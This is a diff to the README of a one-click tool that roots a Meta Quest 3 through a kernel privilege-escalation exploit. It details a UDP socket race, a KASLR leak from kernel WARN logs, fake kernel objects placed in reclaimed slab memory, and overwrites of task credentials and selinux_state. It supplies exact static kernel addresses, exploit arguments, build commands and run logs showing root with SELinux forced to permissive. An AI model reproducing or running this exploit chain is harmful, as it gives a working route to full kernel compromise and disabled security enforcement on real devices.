@@ -1,121 +1,271 @@
 # Cranberry Quest 3 Root - CVE-2026-98276
 
-Zero-capability unprivileged kernel LPE for Meta Quest 3 (`eureka`) on build
-`53145330044500520` (kernel `5.10.252-ge3ce31dc3774`).
+One-click Windows flow that roots a Meta Quest 3 (`eureka`) on build
+`53145330044500520` (kernel `5.10.252-ge3ce31dc3774`), installs and runs
+Singularity Magisk at runtime, provides `su` from both `adb shell` and an app
+UID through the in-memory `/system/bin` mirror, and leaves SELinux
+`Permissive`.
+
+The flow is runtime-only. It writes only to `/data`, `/data/local/tmp`,
+`/data/adb` and tmpfs mounts. It never writes, formats, flashes, remounts or
+`dd`s a partition, and never invokes `fastboot`.
+
+## Quick start
+
+1. Connect the Quest 3 over USB or wireless ADB, with USB debugging authorized.
+2. Make sure the headset is on a fresh boot: `getenforce` must be `Enforcing`
+   and no earlier probe or exploit may have run on this boot.
+3. Double-click `ROOT.bat`, or run:
+
+   ```powershell
+   powershell -ExecutionPolicy Bypass -File .\src\cranberry_oneclick.ps1
+   ```
+
+`ROOT.bat` checks the device, pushes the exploit and payload, runs one filter
+probe to leak the KASLR slide, runs the exploit once, waits for the on-device
+Magisk payload and root session, then verifies:
+
+- `su -c id` returns `uid=0(root) ... context=u:r:magisk:s0`
+- `magiskd` is running with Singularity version `1db2ceaf:MAGISK:D (30700)`
+- `/system/bin/su` and `/system/bin/magisk` are present
+- the full `com.singularity.magisk` manager APK (not the 82 KB stub) is
+  installed and matches the expected SHA-256
+- app-UID `su` through `/data/local/tmp/asuid <manager-uid> /system/bin/su`
+  returns `0`
+- `getenforce` is `Permissive` and `/sys/fs/selinux/enforce` is `0`
+- `rootbeer_result`, `rootbeer_payload_result` and `session.log` contain the
+  expected success markers
+
+Logs are copied to `%TEMP%\cranberry-oneclick-<timestamp>`. After any failed
+probe or exploit attempt, reboot the headset before retrying.
+
+Optional parameters for `cranberry_oneclick.ps1` are `-Serial`, `-PayloadDir`
+and `-ExploitPath`. A host lock file prevents two `ROOT.bat` runs from racing.
+The script also refuses to run if an exploit is already recorded for the
+current boot ID, if another probe/exploit process is running, or if SELinux is
+not `Enforcing` before the run.
 
 ## Verified results
 
-A fresh process launched from `adb shell` (`uid=2000(shell)`, `u:r:shell:s0`,
-SELinux Enforcing, no capabilities) obtained `uid=0` on three independent
-fresh boots. Boot 3 used the adaptive D estimator and multi-round re-grooming
-described below:
+### Fresh-boot one-click run (manager installed fresh)
 
-| Boot ID | KASLR slide | Stage 1 | Stage 2 / root | Root TID | Run elapsed | SELinux after |
-| --- | --- | --- | --- | --- | --- | --- |
-| `0846fa86-925c-4327-ac4a-594faa668497` | `0x2356000000` | attempt 212 | attempt 284 | 6804 | - | Enforcing |
-| `1c3445b7-fd50-4ce9-904f-c5679baff204` | `0x2b40800000` | attempt 14 | attempt 117 | 6463 | - | Enforcing |
-| `fe9a628e-0a02-4e35-b644-6a4633a878b1` | `0x22e0200000` | attempt 61 | attempt 64 | 12998 | 188 ms | Enforcing |
+After rebooting a previously rooted headset to stock state (no `su`, no
+`magiskd`, no `/debug_ramdisk` tmpfs, manager uninstalled, SELinux
+`Enforcing`, boot ID `19e31f91-14c5-4665-92da-4c58262c4ca7`),
+`src/cranberry_oneclick.ps1` completed end to end:
 
-The boot-3 root run was performed with the instrumented development build
-`cve98276_udpwrite_probe` (SHA-256
-`024a731e5eecc1ae4dfc1df5d7e2e8584e3d409947ec8eca36024b50c02193f4`), which
-carries the same race and stage-2 path plus extra diagnostics. The validated
-adaptive/multi-round tuning is ported into `udpwrite.rs`.
+| Item | Result |
+| --- | --- |
+| Boot ID | `19e31f91-14c5-4665-92da-4c58262c4ca7` (unchanged) |
+| Fresh WARN | newest `x28 = 0xffffffe847ae1d38` |
+| KASLR slide | `0x283dc00000` (2 MiB aligned, same in host parser and exploit) |
+| Stage 1 | hit at attempt 17, slot 4, `block_va=0xffffff884f030000` |
+| Stage 1 leak | `task=0xffffff88c3a2e900`, `fake_cred=0xffffff884f037d60` |
+| Stage 2 prep | hit at attempt 67, slot 14, `cb70=1` |
+| Stage 2 final | armed at attempt 67 for `next_t=69`; final ran on attempt 70 |
+| Payload bridge | `uid=0(root)`, `CapEff=000001ffffffffff`, `u:r:kernel:s0` |
+| SELinux during/after | `Enforcing` before; `Permissive`, raw `0` during and after |
+| Root session | `SESSION_RC=0`, `CRANBERRY_PAYLOAD_DONE rc=0`, `EXPLOIT_RC=0` |
+| Magisk daemon | `magiskd=6852`, `ver=1db2ceaf:MAGISK:D (30700)` |
+| Manager install | `sl_magisk_pm=ok`, fresh install via Magisk `su` (was absent) |
+| Manager package | `com.singularity.magisk`, uid `10177`, versionCode `30700`, versionName `1db2ceaf` |
+| Installed APK SHA-256 | `bbf0a5ffa7f170f0a5304facab5b3968add50101e2aff09ecc0e6c9f61580e03` |
+| Host `su -c id` | `uid=0(root) ... context=u:r:magisk:s0` |
+| App-UID `su` (uid 10177) | `id -u` returned `0`; `app_uid_su=0`, `app_uid_su_rc=0` |
+| `/system/bin/su`, `/system/bin/magisk` | present (510,040-byte mirror entries) |
+| `rootbeer_result` | `payload_rc=0`, `root_backend=magisk`, `manager=com.singularity.magisk`, `enforce_final=0` |
 
-## Target
+Key device log lines from that run:
 
-- Device: Meta Quest 3 (`eureka`), user build `53145330044500520`
-- Kernel: `5.10.252-ge3ce31dc3774 #1 SMP PREEMPT Thu Dec 24 18:50:39 PST 2026` (`aarch64`)
-- Starting context: `adb shell`, `uid=2000(shell)`, `u:r:shell:s0`, no capabilities
-- SELinux: `Enforcing` before, during, and after the run
+```text
+BOOT_ID actual=19e31f91-14c5-4665-92da-4c58262c4ca7 valid=true elapsed_ms=0
+KASLR_LOGCAT x28=0xffffffe847ae1d38 static_ctype=0xffffffc009ee1d38 slide=0x283dc00000 valid=true
+KASLR slide=0x283dc00000 source=logcat target=0xffffffe848318810 callback_stage1=0xffffffe84703fa48 ...
+STAGE1_HIT att=17 t=18 enforce=1 mism=5 pid=6632 worker_tid=6639 hit_map=rings hit_slot=4 elapsed_ms=99
+STAGE1_LEAK pid=6632 worker_tid=6639 task=0xffffff88c3a2e900 ... block_va=0xffffff884f030000 ... fake_cred=0xffffff884f037d60 elapsed_ms=129
+STAGE2_PREP_HIT att=67 t=68 slot=14 map=rings cb70=1 cb20=false enforce=1 mism=7 elapsed_ms=178
+STAGE2_FINAL_ARMED att=67 next_t=69 enforce=1 table_hash=0xffffffe8485531d0 table_hash2=0xffffff884f037d20 mask=0 hs2_count=1 hs2_lock=0 elapsed_ms=178
+===== cranberry payload bridge =====
+CRANBERRY_PAYLOAD_START Sat Dec 26 17:35:11 PST 2026
+BRIDGE_PID=6632
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+CapEff:	000001ffffffffff
+BRIDGE_ENFORCE_RAW=0
+BRIDGE_GETENFORCE=Permissive
+BRIDGE_CONTEXT=u:r:kernel:s0
+SESSION_RC=0
+BRIDGE_ENFORCE_AFTER_RAW=0
+BRIDGE_GETENFORCE_AFTER=Permissive
+CRANBERRY_PAYLOAD_DONE rc=0
+EXPLOIT_RC=0
+```
+
+The device log also recorded the fresh payload path:
+`[sl-magisk] manager not installed (com.singularity.magisk); installing` then
+`[sl-magisk] installed manager com.singularity.magisk`, followed by
+`[sl-magisk] done. daemon=up ver=1db2ceaf:MAGISK:D (30700) modules=0 manager=installed`.
+The root session reported `MOUNTED /system/bin entries=405`, built the
+`su`/`magisk` mirror, verified `app_uid_su=0` and `zygote_su_rc=0`, and ended
+with `FINAL_ENFORCE=Permissive raw=0` and `SESSION_DONE`.
+
+### Second fresh-boot run via `ROOT.bat` (manager up to date)
+
+After the first run completed, the headset was rebooted again. The full
+manager remained installed, while root, Magisk and SELinux returned to stock
+(`Enforcing`, no `su`, no `magiskd`, no `/debug_ramdisk` mount; boot ID
+`58c85481-2f46-4298-a366-d16d51e2a617`). Running `ROOT.bat` itself with the
+final scripts completed successfully:
+
+| Item | Result |
+| --- | --- |
+| Fresh WARN / slide | `x28=0xffffffedff2e1d38`, slide `0x2df5400000` |
+| Stage 1 | hit at attempt 33, slot 1 |
+| Stage 2 prep | hit at attempt 71, slot 8 |
+| Payload | `SESSION_RC=0`, `CRANBERRY_PAYLOAD_DONE rc=0` |
+| Manager check | `sl_magisk_pm=up_to_date vcode=30700 vname=1db2ceaf` |
+| Magisk daemon | `magiskd=6616`, `ver=1db2ceaf:MAGISK:D (30700)` |
+| Root / app-UID `su` | `uid=0 ... context=u:r:magisk:s0`; app-UID `id -u` returned `0` |
+| SELinux | `Permissive`, raw `0`, `FINAL_ENFORCE=Permissive raw=0` |
+
+This run also verified staging cleanup after a rooted boot (root-owned files in
+`/data/local/tmp` are removed before new logs are created) and the updated
+payload log line showing that the `/system/bin` mirror is injected by
+`session.sh` immediately after the Magisk payload returns.
+
+### Earlier development proof
+
+The new stage-2 design was first proven on boot
+`8b682909-28c6-49cd-896e-bf984b123ef3` (slide `0x2fe8400000`, stage-1 hit at
+attempt 29, stage-2 prep hit at attempt 81, bridge `SESSION_RC=0`). That boot
+also exposed the package-manager domain issue and the stub-manager fallback
+described below; both were fixed and re-verified by the fresh-boot runs above.
+
+## Repository layout
+
+| Path | Purpose |
+| --- | --- |
+| `ROOT.bat` | Windows double-click wrapper |
+| `src/cranberry_oneclick.ps1` | Host one-click flow and verification |
+| `udpwrite.rs` | CVE-2026-98276 exploit source |
+| `cve98276_udpwrite.exe` | Prebuilt aarch64 ELF exploit (516,408 bytes) |
+| `payload/cranberry_payload.sh` | Bridge exec'd by the exploit |
+| `payload/session.sh` | Root session, Magisk start, mirror, cleanup |
+| `payload/singularity_magisk.sh` | Singularity Magisk runtime installer |
+| `payload/guard.sh` | Background root/mirror guard |
+| `payload/filterprobe2` | KASLR leak helper, staged as `cve98276_filterprobe2` |
+| `payload/singularity-Magisk.apk` | Singularity Magisk APK (6,054,294 bytes) |
+| `payload/librootbeer_su.so` | `LD_PRELOAD` FIFO ownership compatibility shim |
+| `payload/asuid`, `submount`, `fixdir`, `rb_daemon`, `rb_su` | Runtime helpers |
+
+SHA-256 values:
+
+```text
+d7093de8bf9cbd33f8bc52345cc984c1457cb4c17908b64f0df259b8d4bf912d  cve98276_udpwrite.exe
+343771e9a7429ce899b42a13d004155a143fc460fdcccaeffcfca0a144013b82  payload/filterprobe2
+bbf0a5ffa7f170f0a5304facab5b3968add50101e2aff09ecc0e6c9f61580e03  payload/singularity-Magisk.apk
+```
+
+The staged payload is self-contained: no external manager or companion app is
+required or referenced by the on-device scripts; the manager and app-UID test
+subject is `com.singularity.magisk`.
 
 ## How it works
 
-- **Stage 1 - task pointer leak.** Triggers the CVE-2026-98276 UDP socket
-  lifetime race and reclaims the freed order-3 slab page with a populated
-  `io_uring` mapping holding a fake `struct sock`. The fake socket's
-  `sk_data_ready` points at CFI jump-table entry 22 (`sk_stream_kill_queues`).
-  Its queue-head WARN dumps `x19 = sk` and `x21 = x22 = current task` to the
-  kernel log. The exploit reads the WARN with `logcat -b kernel -d`, matching
-  the CPU5 worker TID, and accepts the task pointer when it is valid.
-- **Stage 2 - credential swap.** Repeats the race with `sk_data_ready` pointing
-  at CFI entry 62 (`udp_lib_unhash`). The hlist unlink writes `init_cred` into
-  the worker task's `real_cred` and `cred`. The worker then observes
-  `uid/euid = 0`, normalizes with raw `setresgid(0,0,0)` and
-  `setresuid(0,0,0)`, and signals completion without writing to stdout because
-  its SELinux SID is now `u:r:kernel:s0`.
-- The main thread reads `/proc/self/task/<root_tid>/status` and
-  `attr/current` and prints the proof. The main thread stays in
-  `u:r:shell:s0`.
+### KASLR leak (one probe)
 
-### Adaptive D estimator
-
-Phase 1 races `bind()` on CPU1 against the timestamp ioctl on CPUs 2-5. After
-each completed phase-1 round, for each on-time ioctl CPU `k` (CPU `2+k`), the
-exploit estimates the delay that would have aligned the overlap:
+`payload/filterprobe2` opens tracepoint 56 with `exclude_kernel=1` and applies
+malformed filters through `PERF_EVENT_IOC_SET_FILTER`. The kernel emits
+`process_preds+0x6c8` WARN blocks (`Comm: cve98276_filter`) whose `x28`
+register holds live `_ctype`. The host runs the helper once, parses the newest
+matching WARN block from `logcat -b kernel -d`, and computes:
 
 ```text
-sample_k = bind_ns - ioctl_ns + l1 - lk - k * stagger_ns
-D_next   = median(sample_k for on-time CPUs)
+slide = live_x28 - 0xffffffc009ee1d38
 ```
 
-A rolling window of the last `adapt_win` (default 5) samples is used, and the
-median of the window becomes `D` for the next attempt. This tracks syscall
-duration drift instead of relying on a fixed `D`.
+The slide must be 2 MiB aligned and within the calibrated range. The exploit
+independently parses the newest matching WARN itself (unless an explicit
+18th slide argument is supplied); the host checks that the exploit used the
+same slide.
 
-### Multi-round re-grooming
+### Stage 1 - task pointer leak
 
-The hard `RLIMIT_NOFILE` limit is 32768, so one groom can keep about 1260
-sockets. Grooming `slabs=200` sockets costs roughly 50 ms and gives 197 usable
-kept sockets per round. Worker threads are spawned once and stay alive across
-rounds. If a round exhausts its kept sockets without a stage-1 hit or stage-2
-root, the remaining kept fds are closed and a fresh batch is allocated, up to
-`rounds` (default 8), while respecting the global `max_attempts` budget. The
-`stage`, leaked `task_ptr`, and `held` io_uring mappings persist across rounds.
+The exploit triggers the CVE-2026-98276 UDP socket lifetime race and reclaims
+the freed order-3 slab block with a populated `io_uring` mapping holding 26
+fake `struct sock` objects and a tail of fake kernel objects. The fake
+socket's `sk_data_ready` points at CFI jump-table entry 22
+(`sk_stream_kill_queues`). Its queue-head WARN dumps `x19 = sk`, `x21`/`x22 =
+current task` to the kernel log. The exploit reads the WARN for its CPU5
+worker TID, recovers the order-3 block base from `x19 - slot*0x4c0`, and keeps
+the matched `io_uring` mapping and its file descriptors alive for the rest of
+the run.
 
-### Tuning validation (probe-only runs, no credential swap)
+The fake `proto`/`table`/`hslot`/`cred` objects live in the tail of that held
+block at direct-map addresses `block_va + 0x7b80 ...`. Stage 1 uses adaptive
+`D` and multi-round re-grooming (see also the `RECLAIM start` log fields).
 
-- Adaptive `D`, `slabs=1200`, `rounds=1`: 24/24 runs hit stage 1, attempts
-  4-929, total process elapsed 349-1293 ms.
-- Adaptive `D`, `slabs=200`, `rounds=6..8`: 26/26 runs hit stage 1, total
-  process elapsed 119-687 ms. 23 hit in round 0; 3 missed round 0 and hit in
-  round 1 (at global attempts 245, 289, and 296).
-- Fixed-`D` forced-miss test with `slabs=400`, `rounds=3`, `max_attempts=1200`:
-  1191 attempts across 3 rounds, 0 hits, 0 bind/attach/uring errors, confirming
-  re-groom and cleanup behavior.
+### Stage 2 - SELinux permissive toggle and fake credentials
 
-### Boot-specific constants
+Stage 2 uses two separate callbacks built in fresh attempt pages and pointing
+at the fake `proto`/`table` in the held stage-1 block:
 
-Live addresses depend on the KASLR slide and are guarded by `EXPECTED_BOOT_ID`:
+1. **Prep callback.** `skc_node.pprev` at fake-sock offset `0x70` points at
+   `selinux_state + 4`. The primary hlist unlink writes NULL across
+   `selinux_state+4..+0xb`, clearing the lock/initialized tail bytes needed by
+   the final callback.
+2. **Final callback.** The fake table mask is `0` and its primary hash slot
+   pointer is set to `selinux_state - 8`, so the hslot `count` is the packed
+   word at `selinux_state+0` and the lock is at `selinux_state+4`. The unlink
+   sets `task->real_cred` and `task->cred` to the fake cred and decrements the
+   32-bit count from `0x01010001` to `0x01010000`, which clears the SELinux
+   enforcing byte. The fake cred carries full capabilities
+   (`CAP_FULL=0x000001ffffffffff`); the unlink corruption at `fake_cred+8` is
+   overwritten by raw `setresgid(0,0,0)` and `setresuid(0,0,0)` in the CPU5
+   worker.
 
-```text
-EXPECTED_BOOT_ID    "fe9a628e-0a02-4e35-b644-6a4633a878b1"
-DEFAULT_TARGET      0xffffffe2ea918810  (modprobe_path + 0x80)
-DEFAULT_CALLBACK    0xffffffe2e963fa48  (CFI entry 22 -> sk_stream_kill_queues)
-ZERO_PAGE_PTR       0xffffffe2eaafd000  (empty_zero_page)
-CFI_UDP_LIB_UNHASH  0xffffffe2e963fb88  (CFI entry 62 -> udp_lib_unhash)
-UDP_PROT            0xffffffe2eaa475b8
-INIT_NET            0xffffffe2eaa4e840
-INIT_CRED           0xffffffe2ea9d9d28
-```
+The final callback is **one-shot**: once field `0x70` is cleared, the exploit
+never retries the final callback. A second decrement would turn `0x01010000`
+into `0x0100FFFF`, whose enforcing byte (`0xff`) enforces again. For the same
+reason the starting state must be `Enforcing` (`0x01010001`); the host refuses
+to run otherwise.
 
-`DEFAULT_TARGET = modprobe_path + 0x80` lies inside the 256-byte
-`modprobe_path` buffer past its NUL terminator, so the mandatory
-`__skb_queue_tail` `q->prev` store lands on a harmless writable address.
+Once the worker observes uid 0, it normalizes ids, records its state, and
+`execve`s `/system/bin/sh /data/local/tmp/cranberry_payload.sh` with the held
+`io_uring` fds still open (so the fake tail stays allocated). The bridge
+prints identity, capabilities and SELinux state, runs `session.sh`, and
+prints `SESSION_RC=...` and `CRANBERRY_PAYLOAD_DONE rc=...`.
 
-The KASLR slide is derived from the `process_preds+0x6c8` tracepoint-filter WARN:
-its `x28` register holds `_ctype`. With static `_ctype` at
-`0xffffffc009ee1d38`, the slide must be 2 MiB aligned. For boot 3:
+### Payload, Singularity Magisk and package-manager domain
 
-```text
-0xffffffe2ea0e1d38 - 0xffffffc009ee1d38 = 0x22e0200000
-```
+- After the exploit's `execve`, the bridge/session shell runs as uid 0 with
+  full capabilities in `u:r:kernel:s0`.
+- The exploit cleared `selinux_state` by a direct memory write, so
+  `servicemanager` still has its boot-time cached enforcing value and denies
+  `service_manager find` for `package_service` from the kernel domain even
+  though `getenforce` reports `Permissive` (`cmd: Can't find service: package`).
+- Magisk `su` transitions to `u:r:magisk:s0`, where `pm`/`dumpsys` work. The
+  payload scripts therefore route `pm`, `am` and `dumpsys` calls through
+  `/debug_ramdisk/su` (or `/system/bin/su`) once `su -c 'id -u'` returns 0,
+  with direct execution as fallback.
+- `singularity_magisk.sh` verifies system partitions are read-only, extracts
+  Magisk from the APK into `/data/adb/magisk`, mounts the tmpfs at
+  `/debug_ramdisk`, loads the Magisk live policy, starts `magiskd` early, and
+  installs/updates the full manager before the `post-fs-data` and
+  `boot-complete` stages (retrying after `post-fs-data` if needed).
+- `ensure_manager` checks the installed manager version. Magisk's stub APK is
+  `versionCode=1` / `versionName=1.0`, while the full manager is `30700` /
+  `1db2ceaf`, so a stub or outdated manager is replaced. The healthy path also
+  runs `ensure_manager` before returning, so reruns repair a stub-only install.
+- `session.sh` starts `rb_daemon` and the background `guard.sh`, builds an
+  in-memory `/system/bin` mirror with `submount` (including `su` and `magisk`),
+  verifies the mirror from the init namespace and a zygote namespace, proves
+  app-UID `su`, writes `rootbeer_result`, re-checks SELinux and ends with
+  `FINAL_ENFORCE=Permissive raw=0`.
 
-Update these constants whenever the boot ID or KASLR slide changes. Pass
-`target` and `callback` on the command line as plain hexadecimal without
-underscores.
+### Static symbols
 
-### Static symbol addresses
+Live addresses are `static + slide`. Static values for
+`5.10.252-ge3ce31dc3774`:
 
 | Symbol | Static address |
 | --- | --- |
@@ -124,36 +274,19 @@ underscores.
 | CFI entry 22 (`sk_stream_kill_queues`) | `0xffffffc00943fa48` |
 | CFI entry 62 (`udp_lib_unhash`) | `0xffffffc00943fb88` |
 | `empty_zero_page` | `0xffffffc00a8fd000` |
-| `udp_prot` | `0xffffffc00a8475b8` |
 | `init_net` | `0xffffffc00a84e840` |
-| `init_cred` | `0xffffffc00a7d9d28` |
+| `selinux_state` | `0xffffffc00a9531d8` |
+| `root_user` | `0xffffffc00a7183f8` |
+| `init_groups` | `0xffffffc00a7183f0` |
+| `init_user_ns` | `0xffffffc00a851318` |
 
-Add the KASLR slide to each static address to obtain the live value.
+For the fresh-boot run (`slide=0x283dc00000`):
+`selinux_state=0xffffffe8485531d8`, `root_user=0xffffffe8483183f8`,
+`init_groups=0xffffffe8483183f0`, `init_user_ns=0xffffffe848451318`.
 
-### Fresh-boot procedure
+## Build and command line
 
-1. After a reboot, confirm the build, kernel, SELinux state, and boot ID
-   before relying on prior observations.
-2. Trigger the `process_preds+0x6c8` WARN with the tracepoint filter helper
-   (`cve98276_filterprobe2`; validated helper SHA-256
-   `343771e9a7429ce899b42a13d004155a143fc460fdcccaeffcfca0a144013b82`).
-   The helper opens tracepoint 56 with `exclude_kernel=1` and applies
-   malformed filters through `PERF_EVENT_IOC_SET_FILTER`.
-3. Read the WARN with `adb shell logcat -b kernel -d`, take `x28` as the
-   live `_ctype` pointer, and compute:
-
-   ```text
-   slide = live_x28 - 0xffffffc009ee1d38
-   ```
-
-   Reject the result if the slide is not 2 MiB aligned.
-4. Update `EXPECTED_BOOT_ID` and all live constants in `udpwrite.rs`
-   (`static + slide`), rebuild, and run the exploit once.
-5. After a successful root swap, reboot before running again.
-
-## Build
-
-Validated with the Rust `aarch64-unknown-linux-musl` target and `rust-lld`:
+Validated with Rust `aarch64-unknown-linux-musl` and `rust-lld`:
 
 ```powershell
 $t = rustc --print sysroot
@@ -161,93 +294,53 @@ $lld = "$t\lib\rustlib\x86_64-pc-windows-msvc\bin\rust-lld.exe"
 rustc -O --target aarch64-unknown-linux-musl -C "linker=$lld" -C linker-flavor=ld.lld -C strip=symbols -C panic=abort udpwrite.rs -o cve98276_udpwrite.exe
 ```
 
-The boot-2 binary had SHA-256
-`a62e72cd489d35ced80c419e369de974a730e595984a892bbe724aba7a14bad9`. The
-boot-3-proof probe binary had SHA-256
-`024a731e5eecc1ae4dfc1df5d7e2e8584e3d409947ec8eca36024b50c02193f4`. The
-updated repository source with adaptive D and multi-round grooming compiled to
-a 507,056-byte binary with SHA-256
-`8ec5760c1db15b7b0c5eb758c1e000de8e7b910a143f387372b8e067ad350dc`; its
-boot-ID guard was smoke-tested after a reboot on boot
-`8b682909-28c6-49cd-896e-bf984b123ef3` and aborted as expected before any
-exploit activity.
-
-## Run
-
-```sh
-adb push cve98276_udpwrite.exe /data/local/tmp/cve98276_udpwrite
-adb shell chmod 755 /data/local/tmp/cve98276_udpwrite
-adb shell /data/local/tmp/cve98276_udpwrite 1600 600 100 30000 200 20000 5000 100000 200 1 0xffffffe2ea918810 0xffffffe2e963fa48 1 1 8 1 5
-```
-
-Arguments:
+The one-click runs:
 
 ```text
-max_attempts D_ns stagger_ns Tclose_ns calls lead1_ns lead2_ns extra_ns slabs first_t target callback mode warm rounds adapt adapt_win
+cve98276_udpwrite 1600 600 100 30000 200 20000 5000 100000 200 1 auto auto 1 1 8 1 5
 ```
 
-`rounds`, `adapt`, and `adapt_win` are optional trailing arguments defaulting
-to `8`, `1`, and `5`. With `adapt=1`, `D_ns` is used for the first attempt and
-the rolling adaptive median is used afterward. For another boot, replace
-`target` and `callback` (and the source constants) with that boot's live
-addresses derived from its KASLR slide.
-
-## Evidence (boot 3 excerpt)
+Argument layout:
 
 ```text
-BOOT_ID actual=fe9a628e-0a02-4e35-b644-6a4633a878b1 expected=fe9a628e-0a02-4e35-b644-6a4633a878b1 match=true elapsed_ms=0
-RECLAIM start max_attempts=1600 D_ns=600 stagger_ns=100 Tclose_ns=30000 calls=200 lead1_ns=20000 lead2_ns=5000 extra_ns=100000 slabs=200 first_t=1 target=0xffffffe2ea918810 callback=0xffffffe2e963fa48 mode=1 warm=1 probe=0 verbose=0 warm2k=0 d_step_ns=0 d_mod=40 rmode=0 rit=12 rounds=8 adapt=1 adapt_win=5 cntfrq=19200000 enforce_before=1 freqs=691200,691200,1920000,1920000,1920000,1920000 elapsed_ms=0
-GROOM round=0 slabs=200 objs=5200 alloc_fail=0 std_alloc_us=13214 std_free_us=36279 keep_fds=200 d_hist=[] elapsed_ms=49
-THREADS_READY elapsed_ms=61
-STAGE1_HIT att=61 t=62 enforce=1 mism=5 pid=12992 worker_tid=12998 elapsed_ms=136
-STAGE1_PARSE pid=12992 worker_tid=12998 tries=1 parse_us=49277 found=true elapsed_ms=185
-STAGE1_LEAK pid=12992 worker_tid=12998 task=0xffffff88b0560000 x22=0xffffff88b0560000 fake_sk=0xffffff87956e1c80 valid=1 raw_err=0 real_cred_target=0xffffff88b0560770 cred_target=0xffffff88b0560778 elapsed_ms=185
-STAGE2_ARMED att=61 next_t=63 callback=0xffffffe2e963fb88 real_cred_target=0xffffff88b0560770 cred_target=0xffffff88b0560778 elapsed_ms=185
-STAGE2_HIT att=64 t=65 enforce=1 mism=8 root_flag=true root_done=true elapsed_ms=188
-ROOT_RESULT att=64 t=65 root_flag=true root_done=true root_tid=12998 uid_before=0 euid_before=0 gid_before=-1336539272 egid_before=0 setresgid_ret=0 setresgid_errno=0 setresuid_ret=0 setresuid_errno=0 uid_after=0 euid_after=0 gid_after=0 egid_after=0 enforce=1 elapsed_ms=188
-ROOT_THREAD_STATUS Name:	cve98276_udpwri
-ROOT_THREAD_STATUS Uid:	0	0	0	0
-ROOT_THREAD_STATUS Gid:	0	0	0	0
-ROOT_THREAD_STATUS CapPrm:	000001ffffffffff
-ROOT_THREAD_STATUS CapEff:	000001ffffffffff
-ROOT_THREAD_STATUS CapBnd:	000001ffffffffff
-ROOT_THREAD_STATUS NoNewPrivs:	0
-ROOT_THREAD_STATUS Seccomp:	0
-ROOT_THREAD_CONTEXT path=/proc/self/task/12998/attr/current value=u:r:kernel:s0
-RECLAIM done attempts=65 total_mismatch_attempts=2 bind_errs=0 attach_errs=0 uring_errs=0 held=2 enforce_after=1 now_ns=7820117774479 elapsed_ms=188 rounds_done=65
+max_attempts D_ns stagger_ns Tclose_ns calls lead1_ns lead2_ns extra_ns slabs first_t target callback mode warm rounds adapt adapt_win [slide]
 ```
 
-In the instrumented probe, `rounds_done` printed the global attempt counter;
-the clean repository port prints the actual completed-round count.
+- `target` and `callback` default to runtime derivation for `auto`, `derived`,
+  `0` or absent; plain hexadecimal values override it.
+- Optional argument 18 is an explicit KASLR slide. When omitted, the exploit
+  reads the newest matching WARN from the kernel log itself. If both an
+  explicit slide and logcat parsing are present and disagree, the exploit
+  aborts.
+- `mode=1`, `warm=1`, `rounds=8`, `adapt=1`, `adapt_win=5` are the verified
+  values.
 
-### Post-run checks
+## Operational limits and safety
 
-- Kernel log before and after the boot-3 success gained exactly one WARNING:
-  `WARNING: CPU: 5 PID: 12998 at net/core/stream.c:206 sk_stream_kill_queues`
-  with `x21=x22=0xffffff88b0560000` and `x19=0xffffff87956e1c80`, matching the
-  leaked task pointer and fake socket. No BUG, Oops, or panic lines appeared.
-- SELinux stayed `Enforcing`; the shell stayed `uid=2000(shell)` in
-  `u:r:shell:s0`, and the rooted worker thread showed `uid=0`, full permitted
-  capabilities, and `u:r:kernel:s0`.
-- The device was rebooted immediately after the successful run to reset
-  `init_cred.usage`. The post-reboot boot ID is
-  `8b682909-28c6-49cd-896e-bf984b123ef3`, SELinux Enforcing.
-- Earlier boot-2 checks: the kernel log contained only the expected
-  `sk_stream_kill_queues` WARN plus the earlier `process_preds` WARN, and a
-  120-second monitor after boot-2 success kept the boot ID, SELinux Enforcing,
-  and shell context unchanged. A 70-second monitor after boot-1 success
-  likewise stayed on boot `0846fa86-925c-4327-ac4a-594faa668497` with SELinux
-  `Enforcing`.
-
-## Operational limits
-
-- **One credential swap per boot.** `init_cred.usage` starts at 4; each
-  completed swap (`commit_creds`, then `exit_creds` when the process exits)
-  drops it by 2. After a successful run, reboot before running again. A second
-  swap on the same boot can drive the refcount to zero and free the static
-  `init_cred` through `put_cred_rcu`.
-- Only the worker thread receives the `init_cred` pointers; the main thread
-  remains in the shell context and reports the proof. Do not write to stdout
-  from the rooted worker thread.
-- The `sk_stream_kill_queues` WARN at `net/core/stream.c:206` is expected; it is
-  part of stage 1's leak mechanism.
+- **One probe and one exploit attempt per boot.** `ROOT.bat` takes a host lock
+  and refuses to run if a probe/exploit is active or if `cranberry_exploit.log`
+  already records the current boot ID. After any failed attempt, reboot the
+  headset before retrying.
+- **Start from Enforcing.** The final stage-2 decrement only produces
+  `Permissive` from `0x01010001`; the script requires `getenforce=Enforcing`
+  and raw `1`.
+- **SELinux remains Permissive.** Nothing restores enforcing, and there is no
+  transient `setenforce 1`. Scripts only re-assert permissive (`setenforce 0`
+  when the raw value is not already 0).
+- **Runtime-only root.** A reboot clears `/debug_ramdisk`, the `/system/bin`
+  mirror, `magiskd`/`rb_daemon`/`guard.sh`, and returns SELinux to `Enforcing`.
+  `/data/adb` runtime files, the staged files in `/data/local/tmp`, and the
+  installed full manager app persist; rerun `ROOT.bat` after a reboot to root
+  again.
+- **No partition writes.** `singularity_magisk.sh` checks that `/`, `/system`,
+  `/system_ext`, `/vendor`, `/product`, `/odm` and companion partitions are
+  mounted read-only and refuses to run otherwise. The one-click only pushes
+  files to `/data/local/tmp` and runs the runtime payload.
+- **Calibration scope.** The host script refuses other devices, builds or
+  kernels; the static addresses are specific to kernel
+  `5.10.252-ge3ce31dc3774`.
+- **Kernel log warnings.** The helper's `process_preds+0x6c8` WARN and the
+  stage-1 `sk_stream_kill_queues` WARN are expected parts of the leak.
+  `rb_su` may print a harmless `cannot connect to @rootbeer_daemon: Connection
+  refused` line before falling back to the file socket and still returning
+  root.
